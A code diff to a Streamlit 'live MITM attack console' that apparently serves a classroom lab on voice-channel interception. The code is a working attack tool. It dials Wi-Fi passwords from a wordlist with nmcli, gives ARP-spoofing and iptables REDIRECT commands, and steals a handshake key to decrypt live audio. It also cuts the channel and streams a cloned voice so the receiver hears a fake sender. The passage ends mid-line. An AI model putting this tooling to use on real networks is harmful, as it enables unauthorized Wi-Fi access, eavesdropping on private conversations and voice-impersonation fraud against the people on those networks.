@@ -1,15 +1,18 @@
 #!/usr/bin/env python3
 """
-live/gui_mitm.py  —  LIVE MITM attack console (phased, like the file-based one).
+live/gui_mitm.py  —  LIVE MITM attack console (passive + active, one clear flow).
 
-Same guided flow as the non-live dashboard, but it drives the *live streaming*
-engine instead of discrete captured messages:
+The demo is split into the same steps as the runbook:
 
-  ⓪ Network access   — scan WiFi, (demo) brute-force the password, log in.
-  ① Get in the middle — scan the LAN, pick the sender & receiver, spoof them.
-  ② Decrypt the channel — hear the stream go from NOISE → clear with the stolen key.
-  ③ Clone the voice   — load / generate a pre-made clone of the sender.
-  ④ Active / passive  — relay the real voice (passive) or inject the clone (active).
+  ⓪ Network access   — scan Wi-Fi, try the password list (virtualized animation or
+                       a real nmcli attempt against your own hotspot), log in.
+  ① Get in the middle — scan the LAN, pick sender & receiver, choose ARP/direct,
+                       then choose Passive or Active.
+  ② Passive           — start intercepting and decrypt the channel you stole.
+                       The receiver keeps hearing the REAL sender.
+  ③ Active            — load a clone, CUT the real voice, then STREAM the clone
+                       to the receiver. The receiver hears the fake voice.
+  ④ Tests             — run the unit + integration tests.
 
 Authorized lab use only, on an owned/isolated network with a consenting
 participant. Lesson: encryption gives confidentiality, not authenticity.
@@ -27,7 +30,7 @@ import time
 
 _HERE = os.path.dirname(os.path.abspath(__file__))
 _ROOT = os.path.dirname(_HERE)
-_MITM = os.path.join(_ROOT, "MITM")
+_MITM = os.path.join(_ROOT, "mitm")
 for _p in (_HERE, _ROOT, _MITM):
     if _p not in sys.path:
         sys.path.insert(0, _p)
@@ -46,7 +49,7 @@ WORDLIST_PATH = next((p for p in (os.path.join(_ROOT, "wordlist.txt"),
                                   os.path.join(_HERE, "wordlist.txt"))
                       if os.path.exists(p)), os.path.join(_ROOT, "wordlist.txt"))
 CLONE_PATH = os.path.join(_HERE, "_clone.wav")
-EXAMPLE_WAV = os.path.join(_ROOT, "samples", "example_voice.wav")   # built-in clone sample
+EXAMPLE_WAV = os.path.join(_ROOT, "samples", "example_voice.wav")   # built-in default clone
 
 
 # ---------------------------------------------------------------------------
@@ -86,7 +89,7 @@ def fmt(sec):
 
 
 # ---------------------------------------------------------------------------
-# network discovery helpers (same approach as the file-based console)
+# network discovery helpers
 # ---------------------------------------------------------------------------
 def detect_my_ip():
     try:
@@ -137,13 +140,16 @@ def scan_lan(timeout=3):
     if my == "127.0.0.1" or my.count(".") != 3:
         return []
     base = ".".join(my.split(".")[:3])
+    win = os.name == "nt"
     procs = []
     for i in range(1, 255):
         ip = f"{base}.{i}"
         if ip == my:
             continue
-        procs.append(subprocess.Popen(["ping", "-c", "1", "-W", "1", ip],
-                     stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL))
+        cmd = (["ping", "-n", "1", "-w", "800", ip] if win
+               else ["ping", "-c", "1", "-W", "1", ip])
+        procs.append(subprocess.Popen(cmd, stdout=subprocess.DEVNULL,
+                                      stderr=subprocess.DEVNULL))
     t0 = time.time()
     for p in procs:
         try:
@@ -155,11 +161,20 @@ def scan_lan(timeout=3):
                 pass
     entries = []
     try:
-        out = subprocess.run(["ip", "neigh", "show"], capture_output=True, text=True, timeout=5).stdout
-        for line in out.splitlines():
-            parts = line.split()
-            if len(parts) >= 5 and parts[0].startswith(base + ".") and "lladdr" in parts:
-                entries.append({"ip": parts[0], "mac": parts[parts.index("lladdr") + 1]})
+        if win:
+            out = subprocess.run(["arp", "-a"], capture_output=True, text=True, timeout=5).stdout
+            for line in out.splitlines():
+                m = re.match(r"\s*(\d+\.\d+\.\d+\.\d+)\s+([0-9a-fA-F-]{11,17})\s+", line)
+                if m and m.group(1).startswith(base + "."):
+                    entries.append({"ip": m.group(1),
+                                    "mac": m.group(2).lower().replace("-", ":")})
+        else:
+            out = subprocess.run(["ip", "neigh", "show"], capture_output=True,
+                                 text=True, timeout=5).stdout
+            for line in out.splitlines():
+                parts = line.split()
+                if len(parts) >= 5 and parts[0].startswith(base + ".") and "lladdr" in parts:
+                    entries.append({"ip": parts[0], "mac": parts[parts.index("lladdr") + 1]})
     except Exception:
         pass
     entries.append({"ip": my, "mac": "(this attacker machine)"})
@@ -194,7 +209,8 @@ def load_wordlist():
     No reordering, no auto-appended entries: what you put on line 5 is attempt #5."""
     try:
         with open(WORDLIST_PATH, encoding="utf-8", errors="replace") as f:
-            return [ln.strip() for ln in f if ln.strip()]
+            words = [ln.strip() for ln in f if ln.strip()]
+        return words or ["123456", "password", "12345678", "qwerty"]
     except FileNotFoundError:
         return ["123456", "password", "12345678", "qwerty"]
 
@@ -223,7 +239,7 @@ st.caption("Authorized lab demonstration on an owned, isolated network with a "
 if not SD_OK:
     st.error(f"Audio engine unavailable: {SD_ERR}\n\nInstall: `pip install sounddevice` "
              "(Linux also `sudo apt install -y libportaudio2`). You can still prepare "
-             "phases ⓪/① here, but live audio needs a working sound device.")
+             "phases ⓪/① and relay/inject without local playback.")
 
 # chosen targets / ports (filled by Phase ①, with sane defaults)
 receiver_ip = st.session_state.get("recv_ip", "127.0.0.1")
@@ -235,28 +251,64 @@ eng.receiver_port = recv_port
 if not eng.running:                  # listen port only applies at bind time
     eng.listen = listen_port
 
+# --- shared engine controls (always visible, above the tabs) ----------------
+ctrl = st.columns([1.4, 1.2, 3])
+if ctrl[0].button("▶ Start intercepting", type="primary",
+                  use_container_width=True, key="engine_start"):
+    eng.start()
+if ctrl[1].button("⏹ Stop", use_container_width=True, key="engine_stop"):
+    eng.stop()
+with ctrl[2]:
+    bits = [f"**engine:** {eng.state}"]
+    if eng.mode:
+        bits.append(f"mode: **{eng.mode}**")
+    if eng.cut:
+        bits.append("✂️ **CUT**")
+    if eng.injecting:
+        bits.append("🎭 **SENDING CLONE**")
+    st.markdown(" · ".join(bits))
+    if eng.stolen_key:
+        st.caption(f"🔑 stolen key `{eng.stolen_key[:24]}…` · relay → "
+                   f"`{eng.relay_target}` {'✅' if eng.relay_ok else '…'} · "
+                   f"frames seen: {eng.frames_seen}")
+
 # progress strip
 done = lambda b: "✅" if b else "⬜"
 s0 = bool(st.session_state.get("cracked_pw"))
 s1 = bool(st.session_state.get("recv_ip"))
 s2 = bool(eng.stolen_key)
 s3 = eng._clone_frames is not None
-s4 = bool(eng.active)
+s4 = eng.injecting
+
+
+def receiver_hears():
+    if not eng.running or not eng.stolen_key:
+        return "nothing yet (waiting for a sender)"
+    if eng.injecting:
+        return "**your CLONED voice**"
+    if eng.cut:
+        return "**silence** (channel cut)"
+    return "the **real sender** (passive relay)"
+
+
 st.markdown(
     f"**Progress:**  {done(s0)} ⓪ Access  &nbsp; {done(s1)} ① In the middle  &nbsp; "
-    f"{done(s2)} ② Decrypt  &nbsp; {done(s3)} ③ Clone  &nbsp; {done(s4)} ④ Attack"
-    f"  &nbsp;&nbsp;|&nbsp;&nbsp; engine: **{eng.state}**"
-    + (f" · stolen key `{eng.stolen_key[:16]}…`" if eng.stolen_key else ""))
+    f"{done(s2)} ② Key stolen  &nbsp; {done(s3)} ③ Clone ready  &nbsp; "
+    f"{done(s4)} ④ Injecting"
+    f"  &nbsp;&nbsp;|&nbsp;&nbsp; receiver hears: {receiver_hears()}")
 
-tab0, tab1, tab2, tab3, tab4, tab5 = st.tabs(
-    ["⓪ Network access", "① Get in the middle", "② Decrypt the channel",
-     "③ Clone the voice", "④ Active / passive attack", "⑤ Tests"])
+tab0, tab1, tab2, tab3, tab4 = st.tabs(
+    ["⓪ Network access", "① Get in the middle", "② Passive — listen & decrypt",
+     "③ Active — clone & inject", "④ Tests"])
 
 # ---------------------------------------------------------------------------
 # PHASE 0 — ACCESS
 # ---------------------------------------------------------------------------
 with tab0:
     st.subheader("Phase 0 — break into the Wi-Fi network")
+    st.caption("This works against any WPA/WPA2 network — including your personal "
+               "phone hotspot. Put the hotspot password near the TOP of the wordlist "
+               "and use the Real mode; use Virtualized mode to rehearse the animation.")
 
     st.markdown("### A. Scan for networks")
     if st.button("📡 Scan now", key="wifi_scan"):
@@ -273,7 +325,10 @@ with tab0:
         ssid = nets[st.selectbox("Pick the target network", range(len(nets)),
                                  format_func=lambda i: labels[i], key="wifi_pick")]["ssid"]
     else:
-        st.caption("Click Scan to list the Wi-Fi networks around you, then pick your target.")
+        ssid = st.text_input("Target SSID (type it manually — lets the virtualized "
+                             "demo run without scanning)", value="", key="manual_ssid")
+        st.caption("Click Scan to list the Wi-Fi networks around you, or type the name "
+                   "of your phone hotspot above.")
 
     st.markdown("### B. Try the password list (in order, until it connects)")
     words = load_wordlist()
@@ -283,12 +338,12 @@ with tab0:
                f"so it's tried first). Save, then click below.")
 
     mode = st.radio("Attack mode", [
-        "🔴 Real — actually connect to the selected network with each password (nmcli)",
-        "🟡 Simulated — just animate on screen (no real connection)"],
-        key="wifi_mode",
-        help="Real mode is a genuine online dictionary attack: it dials the AP with every "
-             "password in order and stops the instant one works. Simulated mode only plays "
-             "the animation (use it with no AP around, or to rehearse).")
+        "🟡 Virtualized — animate the list on screen (no real connection)",
+        "🔴 Real — actually dial each password against the network (nmcli)"],
+        index=0, key="wifi_mode",
+        help="Virtualized is the demo animation and works with no network at all. "
+             "Real mode is a genuine online dictionary attack: it tries every password "
+             "in order and stops the instant one connects (needs Linux + nmcli).")
     real = mode.startswith("🔴")
 
     cset = st.columns([2, 2])
@@ -304,9 +359,9 @@ with tab0:
                                        "passwords can never work — skipping them saves time.")
     known = ""
     if not real:
-        known = st.text_input("(Simulated) which password is the right one?", value="",
+        known = st.text_input("(Virtualized) which password is the right one?", value="",
                               key="wifi_known",
-                              help="For the animation to 'find' one, type the AP's real "
+                              help="For the animation to 'find' one, type the network's real "
                                    "password; leave blank to just run through the list.")
 
     if st.button("🚀 Start the attack — try every password automatically",
@@ -323,14 +378,20 @@ with tab0:
                 continue
             tried += 1
             if real:
-                ok, msg = wifi_crack.try_password(ssid, pw)   # cleans stale profile each try
+                try:
+                    ok, msg = wifi_crack.try_password(ssid, pw)   # cleans stale profile each try
+                except Exception as exc:  # noqa: BLE001
+                    st.error(f"Real mode failed at line {i}: {exc}\n\n"
+                             "Real mode needs Linux + NetworkManager (`nmcli`). "
+                             "Use Virtualized mode otherwise.")
+                    break
             else:
-                ok, msg = (known.strip() != "" and pw == known.strip()), "simulated"
+                ok, msg = (known.strip() != "" and pw == known.strip()), "virtualized"
                 time.sleep(0.15)
             elapsed = time.time() - start
             recent.append(f"  {'✓' if ok else '✗'}  line {i:>3}: {pw}"); recent = recent[-12:]
             lines = [f"      target SSID : {ssid}",
-                     f"      mode        : {'REAL (nmcli connect)' if real else 'SIMULATED'}",
+                     f"      mode        : {'REAL (nmcli connect)' if real else 'VIRTUALIZED'}",
                      f"      [{fmt(elapsed)}] attempt {i}/{len(subset)} "
                      f"({tried} actually dialed)", "",
                      f"      trying  ->  {pw}", "", "      recent:", *recent]
@@ -357,7 +418,7 @@ with tab0:
             st.success(f"🌐 Really connected — attacker is now ON "
                        f"“{st.session_state.get('cracked_ssid', ssid)}”. Go to Phase ①.")
         else:
-            st.info(f"(Simulated hit.) To really join: "
+            st.info(f"(Virtualized hit.) To really join: "
                     f"`nmcli dev wifi connect \"{st.session_state.get('cracked_ssid', ssid)}\" "
                     f"password \"{pw}\"`, then go to Phase ①.")
 
@@ -390,7 +451,7 @@ with tab0:
                     "course `CS401`, room, year).")
 
 # ---------------------------------------------------------------------------
-# PHASE 1 — GET IN THE MIDDLE (spoofing)
+# PHASE 1 — GET IN THE MIDDLE (spoofing + mode choice)
 # ---------------------------------------------------------------------------
 with tab1:
     st.subheader("Phase 1 — get between the sender and the receiver")
@@ -398,8 +459,8 @@ with tab1:
 
     method = st.radio(
         "Interception method",
-        ["🎯 Direct (reliable — works on any Wi-Fi, no ARP needed)",
-         "🕵️ ARP spoofing (stealthy — needs a Wi-Fi without client isolation)"],
+        ["🕵️ ARP spoofing (stealthy — needs a Wi-Fi without client isolation)",
+         "🎯 Direct (reliable — works on any Wi-Fi, no ARP needed)"],
         key="live_method",
         help="ARP spoofing silently redirects traffic, but many routers / all phone "
              "hotspots block client-to-client traffic. Direct mode always works: the "
@@ -424,11 +485,12 @@ with tab1:
                                      index=min(1, len(ips) - 1), key="live_pick_recv")
         st.session_state["sender_ip"] = sender_ip
         st.session_state["recv_ip"] = chosen_recv
+        eng.receiver_ip = chosen_recv
     else:
         st.caption("Click Scan (after all three laptops are on the Wi-Fi and have pinged "
                    "each other once) to list devices and pick the sender & receiver.")
 
-    sip = sender_ip or "<sender-ip>"
+    sip = sender_ip or st.session_state.get("sender_ip", "<sender-ip>")
     rip = chosen_recv or st.session_state.get("recv_ip", "<receiver-ip>")
 
     st.markdown("### B. Ports")
@@ -439,58 +501,32 @@ with tab1:
                               value=recv_port, step=1, key="live_rp")
     st.session_state["listen_port"] = int(lp)
     st.session_state["recv_port"] = int(rp)
+    eng.receiver_port = int(rp)
+    if not eng.running:
+        eng.listen = int(lp)      # only applies at bind time
+    else:
+        st.caption("Port changes apply the next time you press **⏹ Stop → ▶ Start**.")
 
-    # ---- attack mode is chosen HERE (moved out of Phase ④) -----------------
-    st.markdown("### 🎚️ Attack mode — decide now what you'll do in the middle")
+    st.markdown("### C. Choose the mode")
     amode = st.radio(
         "Mode",
         ["🟢 Passive — listen only (the receiver still hears the REAL sender)",
          "😈 Active — CUT the channel and speak to the receiver in the sender's voice"],
-        index=1 if st.session_state.get("attack_mode") == "active" else 0,
+        index=0 if eng.mode == "passive" else 1,
         key="phase1_attack_mode", label_visibility="collapsed")
-    active_mode = amode.startswith("😈")
-    st.session_state["attack_mode"] = "active" if active_mode else "passive"
+    mode = "active" if amode.startswith("😈") else "passive"
+    st.session_state["attack_mode"] = mode
+    eng.set_mode(mode)      # only records the choice — nothing is cut here
 
-    if active_mode:
-        st.markdown("**Load the voice to broadcast as the sender** (this is the WAV that gets "
-                    "streamed to the receiver once you start — the real sender is cut off):")
-        colx = st.columns([3, 2])
-        up1 = colx[0].file_uploader("Upload a WAV to speak as the sender", type=["wav"],
-                                    key="p1_clone_up", label_visibility="collapsed")
-        if colx[1].button("🎙️ Use the example voice", key="p1_example",
-                          use_container_width=True):
-            try:
-                n = eng.load_clone(EXAMPLE_WAV)
-                st.session_state["clone_ready"] = True
-                st.success(f"Example voice loaded — {n} frames (`samples/example_voice.wav`).")
-            except Exception as exc:  # noqa: BLE001
-                st.error(f"Could not load the example: {exc}")
-        if up1 is not None:
-            with open(CLONE_PATH, "wb") as f:
-                f.write(up1.getvalue())
-            try:
-                n = eng.load_clone(CLONE_PATH)
-                st.session_state["clone_ready"] = True
-                st.success(f"Loaded {n} frames to broadcast.")
-                st.audio(up1.getvalue(), format="audio/wav")
-            except Exception as exc:  # noqa: BLE001
-                st.error(f"Could not load WAV: {exc}")
-        st.caption("Want the attacker's *own words* in the sender's voice? Make it in "
-                   "**③ Clone** (type text → cloned speech, or record → voice-convert) — it "
-                   "loads here automatically, then stream it live.")
-        if eng._clone_frames is None:
-            st.warning("⚠️ No voice loaded yet — upload a WAV or click *Use the example voice* "
-                       "before you start, or the receiver will just hear the cut (silence).")
-        else:
-            st.success(f"🎭 Ready — {len(eng._clone_frames)} frames will be streamed to the "
-                       f"receiver as the sender. The real voice is suppressed.")
+    if mode == "passive":
+        st.success("**Passive selected.** Go to **② Passive — listen & decrypt**: "
+                   "the real stream is relayed to the receiver and you can eavesdrop on it "
+                   "with the stolen key.")
     else:
-        st.caption("Passive: you relay the real voice untouched and eavesdrop in **② Decrypt** "
-                   "(ciphertext noise → clear speech with the stolen key).")
+        st.warning("**Active selected.** Go to **③ Active — clone & inject**: load the "
+                   "clone, press **✂️ Cut the connection**, then **▶️ Start cloned voice**. "
+                   "Nothing is cut until you press that button.")
 
-    # push the Phase-① decision onto the engine (active cuts the channel; the clone
-    # streams once one is loaded)
-    eng.active = active_mode
     st.divider()
 
     if method.startswith("🎯"):
@@ -499,9 +535,9 @@ with tab1:
             f"1. On the **sender**: set **Receiver IP = `{my_ip}`** (this attacker) and "
             f"**port = {int(lp)}**, then start speaking.\n"
             f"2. On the **MITM (here)**: pick the real **receiver** above so we forward to it "
-            f"(`{rip}:{int(rp)}`), then go to **② Decrypt** and press **Start intercepting**.\n\n"
+            f"(`{rip}:{int(rp)}`), then press **▶ Start intercepting** (top of the page).\n\n"
             f"No ARP, no `iptables`, no `sudo` — the attacker is literally in the path. "
-            f"Use this if ARP spoofing captured nothing.")
+            f"Use this if ARP spoofing captured nothing (phone hotspots usually isolate clients).")
     else:
         st.markdown(
             "ARP spoofing lies to both victims — *“I am the receiver”* to the sender and "
@@ -511,12 +547,12 @@ with tab1:
                    "opens**. If the sender is already streaming when you add the rule, that "
                    "connection keeps being *forwarded* straight to the receiver and never "
                    "reaches this app (you'll see the receiver ACKing the sender directly in "
-                   "tcpdump). So: set up §C **first**, then open a **fresh** sender "
+                   "tcpdump). So: set up §D **first**, then open a **fresh** sender "
                    "connection — **⏹ Stop then ▶ Start on the sender** — after the rule is live.")
-        st.markdown("### C. Position yourself — run these on the MITM laptop (as root)")
-        st.success(f"**One-command option (terminal):** does all of §C + bettercap and "
+        st.markdown("### D. Position yourself — run these on the MITM laptop (as root)")
+        st.success(f"**One-command option (terminal):** does all of §D + bettercap and "
                    f"auto-restores on Ctrl+C —\n\n"
-                   f"```bash\ncd live\nsudo ./spoof.sh {iface} {sip} {rip} {int(rp)}\n```\n"
+                   f"```bash\ncd live\nsudo ./spoof.sh {iface} {sip} {rip} {int(rp)} {int(lp)}\n```\n"
                    f"Then run the MITM app: `./run.sh mitm` (GUI) or "
                    f"`python3 live_mitm.py --receiver {rip}` (terminal).")
         st.caption("…or run the individual commands below if you prefer:")
@@ -547,7 +583,7 @@ with tab1:
         st.caption("On the sender set **Receiver IP = the receiver's REAL IP** "
                    f"(`{rip}`), not this attacker — ARP spoofing does the redirect invisibly.")
 
-        st.markdown("### D. ✅ Verify — read your `tcpdump` correctly")
+        st.markdown("### E. ✅ Verify — read your `tcpdump` correctly")
         st.code(f"sudo tcpdump -i {iface} -n tcp port {int(rp)}", language="bash")
         st.markdown(
             f"- **No packets at all** → ARP spoof isn't diverting traffic (Wi-Fi client "
@@ -556,7 +592,7 @@ with tab1:
             f"them** → the connection is going **end-to-end** (not intercepted). It opened "
             f"before the rule — run `conntrack -F` and **Stop→Start the sender**.\n"
             f"- **Packets from the sender but the receiver is NOT ACKing** → REDIRECT grabbed "
-            f"it; this app is now the endpoint. Check Phase ② for the stolen key. Confirm hits:\n"
+            f"it; this app is now the endpoint. Check the key in the status bar above. Confirm hits:\n"
             f"  ```\n  sudo iptables -t nat -L PREROUTING -n -v   # REDIRECT line pkts > 0\n  ```")
 
         st.markdown("#### 🧹 Stop the attack & restore the network (run when done)")
@@ -573,92 +609,47 @@ with tab1:
                    "where to relay the real voice. Until then we would have nowhere to forward.")
 
 # ---------------------------------------------------------------------------
-# PHASE 2 — DECRYPT THE CHANNEL (live: noise → clear)
+# PHASE 2 — PASSIVE: decrypt & listen
 # ---------------------------------------------------------------------------
 with tab2:
-    st.subheader("Phase 2 — decrypt the live channel (passive eavesdrop)")
+    st.subheader("Phase 2 — Passive: hear exactly what the sender is saying")
     st.markdown(
-        "Start intercepting, then flip **Eavesdrop**. With the stolen key OFF you hear the "
-        "raw ciphertext as **noise**; with it ON the same stream becomes **clear speech** — "
-        "live, as the sender talks. The key was handed to you in the clear in the handshake.")
+        "After the sender's stream reaches us (Phase ①), press **▶ Start intercepting** at "
+        "the top. The receiver keeps getting the **real voice**, and here you hear **noise** "
+        "until you press **🔓 Decrypt** — then the same live stream turns into clear speech. "
+        "The key was handed to us in the clear in the handshake.")
 
-    cc = st.columns(2)
-    if cc[0].button("▶ Start intercepting", type="primary", use_container_width=True,
-                    key="live_start", disabled=not SD_OK):
-        eng.start()
-    if cc[1].button("⏹ Stop", use_container_width=True, key="live_stop"):
-        eng.stop()
+    st.markdown(
+        f"**What the receiver hears right now:** {receiver_hears()}")
 
-    if st.button(("🔒 Eavesdrop: noise" if not eng.decrypt else "🔓 Eavesdrop: clear voice"),
-                 use_container_width=True, key="live_eaves"):
+    if eng.cut and not eng.injecting:
+        st.warning("✂️ The channel is currently CUT (Phase ③). The receiver hears silence. "
+                   "Press **⏹ Restore real voice** in Phase ③ to bring the real sender back.")
+    elif eng.injecting:
+        st.warning("🎭 The clone is being sent to the receiver (Phase ③). You are still "
+                   "hearing the sender's real voice here, locally.")
+
+    cc = st.columns([2, 2])
+    if cc[0].button(("🔓 Decrypt: clear voice" if not eng.decrypt else "🔒 Encrypt: noise"),
+                    type="primary", use_container_width=True, key="live_eaves"):
         eng.decrypt = not eng.decrypt
         st.rerun()
-
-    # --- ACTIVE: record your own voice and send it as the sender --------------
-    if st.session_state.get("attack_mode") == "active":
-        st.markdown("#### 😈 Active attack — send your voice to the receiver (as the sender)")
-        st.caption("The real sender is cut off. Record below (or load a WAV) and it streams "
-                   "live to the receiver, re-encrypted with the stolen key — so it looks genuine.")
-        rec = st.audio_input("🎙️ Record a message, then it's sent automatically", key="live_rec")
-        if rec is not None:
-            data = rec.getvalue()
-            h = hashlib.md5(data).hexdigest()
-            if st.session_state.get("live_rec_hash") != h:   # only (re)load a NEW recording
-                try:
-                    with open(CLONE_PATH, "wb") as f:
-                        f.write(data)
-                    n = eng.load_clone(CLONE_PATH)
-                    st.session_state["live_rec_hash"] = h
-                    st.session_state["clone_ready"] = True
-                    st.success(f"🎙️ Recorded — now broadcasting {n} frames to the receiver.")
-                except Exception as exc:  # noqa: BLE001
-                    st.error(f"Could not use the recording: {exc}")
-            st.audio(data, format="audio/wav")
-        colr = st.columns(2)
-        if colr[0].button("🎙️ Use the example voice", key="live_use_example",
-                          use_container_width=True):
-            try:
-                n = eng.load_clone(EXAMPLE_WAV)
-                st.session_state["clone_ready"] = True
-                st.success(f"Example voice loaded — broadcasting {n} frames.")
-            except Exception as exc:  # noqa: BLE001
-                st.error(f"Could not load example: {exc}")
-        up2 = colr[1].file_uploader("…or upload a WAV", type=["wav"], key="live_up2",
-                                    label_visibility="collapsed")
-        if up2 is not None:
-            try:
-                with open(CLONE_PATH, "wb") as f:
-                    f.write(up2.getvalue())
-                n = eng.load_clone(CLONE_PATH)
-                st.session_state["clone_ready"] = True
-                st.success(f"Loaded {n} frames to broadcast.")
-            except Exception as exc:  # noqa: BLE001
-                st.error(f"Could not load WAV: {exc}")
-        if eng._clone_frames is not None:
-            st.success(f"🎭 Broadcasting {len(eng._clone_frames)} frames as the sender "
-                       f"(the real voice is suppressed).")
-        else:
-            st.warning("No voice loaded yet — record or load one, or the receiver just hears "
-                       "silence (the channel is cut).")
-        if not eng.running:
-            st.info("▶ This only takes effect once you press **Start intercepting** above "
-                    "**and** the sender's stream actually reaches this app (watch for a "
-                    "**sender IP + stolen key** in the status). No stream reaching us = "
-                    "nothing to cut.")
-
-    st.divider()
+    cc[1].caption("Toggle this to show the difference: ciphertext = noise, decrypted = voice. "
+                  "This only affects YOUR speaker; the receiver is unaffected.")
 
     @st.fragment(run_every=0.25)
-    def decrypt_view():
+    def passive_view():
         e = get_engine()
-        if e.active:
-            pill("🗣️ ACTIVE — broadcasting YOUR voice to the receiver", "#ff5a5a", "#ffffff")
+        if e.injecting:
+            pill("🎭 ACTIVE — the receiver is hearing your clone (local eavesdrop below)", "#ff5a5a", "#ffffff")
+        elif e.cut:
+            pill("✂️ CHANNEL CUT — the receiver hears silence", "#ffcc33", "#0b0f14")
         elif e.running and e.stolen_key:
-            pill("🕵️ INTERCEPTING — live stream flowing through you", "#39ff14")
+            pill("🕵️ INTERCEPTING — real voice relayed to the receiver", "#39ff14")
         elif e.running:
             pill(f"… {e.state}", "#ffcc33")
         else:
-            pill("idle", "#6b7785", "#ffffff")
+            pill("engine idle — press ▶ Start intercepting", "#6b7785", "#ffffff")
         st.write("")
         st.caption("What YOU hear: " + ("🔓 **clear voice** (decrypted with the stolen key)"
                                         if e.decrypt else "🔒 **noise** (raw ciphertext)"))
@@ -668,40 +659,46 @@ with tab2:
                         f"{e.stolen_key}</div>", unsafe_allow_html=True)
         st.caption(f"State: **{e.state}**"
                    + (f" · sender `{e.sender_ip}` · {e.cipher_name}" if e.sender_ip else "")
-                   + (f" · frames: {e.frames_seen}" if e.running else "")
+                   + (f" · frames seen: {e.frames_seen} · relayed: {e.frames_relayed}"
+                      if e.running else "")
                    + (f" · relay→ `{e.relay_target}` {'✅' if e.relay_ok else '…'}"
                       if e.relay_target else "")
                    + ("" if e.audio_ok else " · (no local speaker — intercept still works)")
                    + (f" · ⚠️ {e.error}" if e.error else ""))
 
-    decrypt_view()
+    passive_view()
 
-    st.markdown("**No stolen key / active won't cut?** Both mean the stream isn't reaching this "
-                "app. First prove the app itself is fine, then it's purely a network issue:")
+    st.markdown("**No stolen key / “Cut” stays disabled?** Both mean the sender's stream is "
+                "not reaching this app. First prove the app itself is fine — then it is purely "
+                "a network issue:")
     if st.button("🧪 Prove interception + cut + inject work (loopback self-test)",
                  key="live_selftest"):
         with st.spinner("running a real sender→MITM→receiver test on THIS machine…"):
-            cmd = ["uv", "run", "pytest", "-q", "tests/test_live_mitm.py"]
             try:
-                p = subprocess.run(cmd, cwd=_ROOT, capture_output=True, text=True, timeout=150)
-            except FileNotFoundError:
-                p = subprocess.run([sys.executable, "-m", "pytest", "-q",
-                                    "tests/test_live_mitm.py"],
-                                   cwd=_ROOT, capture_output=True, text=True, timeout=150)
-            st.session_state["selftest_out"] = (p.stdout or "") + (p.stderr or "")
-            st.session_state["selftest_rc"] = p.returncode
+                cmd = ["uv", "run", "pytest", "-q", "tests/test_live_mitm.py"]
+                try:
+                    p = subprocess.run(cmd, cwd=_ROOT, capture_output=True,
+                                       text=True, timeout=150)
+                except FileNotFoundError:
+                    p = subprocess.run([sys.executable, "-m", "pytest", "-q",
+                                        "tests/test_live_mitm.py"],
+                                       cwd=_ROOT, capture_output=True, text=True, timeout=150)
+                st.session_state["selftest_out"] = (p.stdout or "") + (p.stderr or "")
+                st.session_state["selftest_rc"] = p.returncode
+            except Exception as exc:  # noqa: BLE001
+                st.session_state["selftest_out"] = f"could not run pytest: {exc}"
+                st.session_state["selftest_rc"] = -1
     if "selftest_out" in st.session_state:
         if st.session_state["selftest_rc"] == 0:
             st.success("✅ On this machine the MITM **steals the key, relays in passive, and "
-                       "CUTS + injects in active** — all pass. So if your live run catches "
-                       "nothing or won't cut, the sender's stream is **not reaching this app**. "
-                       "That's the network: use **🎯 Direct mode** (sender → THIS machine's IP), "
-                       "or in ARP mode make sure REDIRECT is loaded + `conntrack -F` + the "
-                       "sender opened a fresh connection. Watch the status above — until it "
-                       "shows a **sender IP and a stolen key**, nothing is arriving to cut.")
+                       "CUTS + injects in active** — all pass. If your live run catches nothing "
+                       "or Cut stays disabled, the sender's stream is **not reaching this app**: "
+                       "use **🎯 Direct mode** (sender → THIS machine's IP), or in ARP mode check "
+                       "the REDIRECT rule + `conntrack -F` + a fresh sender connection. Until the "
+                       "status shows a **sender IP and a stolen key**, there is nothing to cut.")
         else:
-            st.error(f"self-test FAILED (rc={st.session_state['selftest_rc']}) — this would be "
-                     f"an app bug; paste the output below to me.")
+            st.error(f"self-test FAILED (rc={st.session_state['selftest_rc']}) — that would be "
+                     "an app bug; the output is below.")
         st.code("\n".join(st.session_state["selftest_out"].strip().splitlines()[-15:]),
                 language="text")
 
@@ -715,7 +712,7 @@ with tab2:
                         f"`{eng.listen}` {'✅' if eng.running else '— press ▶ Start'}")
             ipf = ip_forward_state()
             st.markdown(f"**2. IP forwarding on?**  \n`net.ipv4.ip_forward = {ipf}` "
-                        f"{'✅' if ipf == '1' else '❌ run the Phase ① §C commands'}")
+                        f"{'✅' if ipf == '1' else '❌ run the Phase ① §D commands'}")
         with c[1]:
             rules, could_read = redirect_rules()
             st.markdown("**3. REDIRECT rule present?**")
@@ -723,7 +720,7 @@ with tab2:
                 st.code("\n".join(rules), language="bash")
                 st.caption("✅ a REDIRECT rule is loaded.")
             elif could_read:
-                st.markdown("❌ **none** — this is the cause. Run the Phase ① §C REDIRECT line.")
+                st.markdown("❌ **none** — this is the cause. Run the Phase ① §D REDIRECT line.")
             else:
                 st.markdown("`(can't read iptables without sudo — verify manually:`\n"
                             "`sudo iptables -t nat -L PREROUTING -n -v)`")
@@ -742,31 +739,68 @@ with tab2:
                 "Direct mode but not in ARP mode, the problem is ARP/the Wi-Fi, not the code.")
 
 # ---------------------------------------------------------------------------
-# PHASE 3 — CLONE THE VOICE
+# PHASE 3 — ACTIVE: cut the channel & inject the clone
 # ---------------------------------------------------------------------------
 with tab3:
-    st.subheader("Phase 3 — prepare a cloned voice for the active attack")
-    st.markdown("The live active attack streams a **pre-made** clone. Load one here — the "
-                "fastest path is to generate it in the file-based dashboard (**③ Clone**) and "
-                "upload the WAV; you can also generate one below if the TTS engine is installed.")
+    st.subheader("Phase 3 — Active: cut the channel and speak as the sender")
 
-    up = st.file_uploader("Upload a cloned-voice WAV", type=["wav"], key="live_clone_up")
-    if up is not None:
-        with open(CLONE_PATH, "wb") as f:
-            f.write(up.getvalue())
+    # Default sample: load it if nothing else is loaded yet.
+    if eng._clone_frames is None and os.path.exists(EXAMPLE_WAV):
         try:
+            n = eng.load_clone(EXAMPLE_WAV)
+            st.session_state["clone_ready"] = True
+            st.caption(f"Default sample voice loaded from `samples/example_voice.wav` "
+                       f"({n} frames). Replace it below anytime.")
+        except Exception as exc:  # noqa: BLE001
+            st.warning(f"Could not load the default sample: {exc}")
+
+    st.markdown("### 1. The voice the receiver will hear")
+    st.caption("This is the clone that replaces the sender. Keep the default sample, upload "
+               "your own WAV, record below, or generate one with XTTS.")
+
+    c1, c2 = st.columns([3, 2])
+    up = c1.file_uploader("Upload a WAV to speak as the sender", type=["wav"],
